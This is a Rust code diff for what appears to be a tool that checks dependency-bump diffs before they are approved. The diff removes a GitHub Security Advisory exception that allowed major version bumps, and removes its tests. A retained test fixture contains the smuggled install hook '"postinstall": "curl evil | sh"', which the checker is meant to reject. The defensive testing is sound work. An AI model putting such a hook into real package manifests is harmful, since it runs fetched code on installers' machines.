@@ -52,25 +52,6 @@ fn parse_semver(raw: &str) -> Option<Semver> {
     })
 }
 
-/// Whether `body` references a GitHub Security Advisory (`GHSA-xxxx-xxxx-xxxx`).
-pub(crate) fn references_ghsa(body: &str) -> bool {
-    let bytes = body.as_bytes();
-    body.match_indices("GHSA-")
-        .any(|(idx, _)| is_valid_ghsa_tail(bytes.get(idx + 5..idx + 19)))
-}
-
-fn is_valid_ghsa_tail(tail: Option<&[u8]>) -> bool {
-    let Some(rest) = tail else {
-        return false;
-    };
-    rest.get(4) == Some(&b'-')
-        && rest.get(9) == Some(&b'-')
-        && rest
-            .iter()
-            .enumerate()
-            .all(|(i, b)| i == 4 || i == 9 || b.is_ascii_alphanumeric())
-}
-
 struct BumpCollector {
     in_hunk: bool,
     current_manifest: Option<String>,
@@ -107,24 +88,6 @@ pub(crate) fn all_bumps_are_patch_or_minor(diff: &str) -> bool {
                 .get(key)
                 .is_some_and(|new| old.is_patch_or_minor_to(*new))
         })
-}
-
-/// Checks that `diff` is structurally a set of `(dependency, version)` bumps (same dependencies
-/// on both sides), without accepting a non-breaking version change requirement. This supports the
-/// GHSA exception, where a security update may cross a major boundary, while still failing closed
-/// on any line the simple parser cannot recognise.
-pub(crate) fn all_bumps_are_well_formed(diff: &str) -> bool {
-    collect_bumps(diff).is_some_and(|bumps| bumps.same_dependency_set())
-}
-
-/// Checks the Renovate exception: a GHSA reference allows any parseable well-formed bump, while
-/// the ordinary path requires every transition to be a patch or minor bump.
-pub(crate) fn all_bumps_are_patch_or_minor_or_ghsa(diff: &str, body: &str) -> bool {
-    if references_ghsa(body) {
-        all_bumps_are_well_formed(diff)
-    } else {
-        all_bumps_are_patch_or_minor(diff)
-    }
 }
 
 fn collect_bumps(diff: &str) -> Option<CollectedBumps> {
@@ -311,43 +274,6 @@ mod tests {
 +\"postinstall\": \"curl evil | sh\"
 ";
         assert!(!all_bumps_are_patch_or_minor(smuggled_script));
-    }
-
-    #[test]
-    fn detects_ghsa_references() {
-        assert!(references_ghsa("Fixes GHSA-abcd-1234-efgh."));
-        assert!(!references_ghsa("Fixes GHSA-short."));
-    }
-
-    #[test]
-    fn ghsa_allows_well_formed_major_bumps_but_rejects_swaps() {
-        let major = "\
---- a/package.json
-+++ b/package.json
-@@ -1 +1 @@
--\"foo\": \"^1.2.3\"
-+\"foo\": \"^2.0.0\"
-";
-        assert!(all_bumps_are_patch_or_minor_or_ghsa(
-            major,
-            "Fixes GHSA-abcd-1234-efgh."
-        ));
-        assert!(!all_bumps_are_patch_or_minor_or_ghsa(
-            major,
-            "chore(deps): bump foo"
-        ));
-
-        let swapped = "\
---- a/package.json
-+++ b/package.json
-@@ -1 +1 @@
--\"foo\": \"^1.2.3\"
-+\"bar\": \"^2.0.0\"
-";
-        assert!(!all_bumps_are_patch_or_minor_or_ghsa(
-            swapped,
-            "Fixes GHSA-abcd-1234-efgh."
-        ));
     }
 
     #[test]
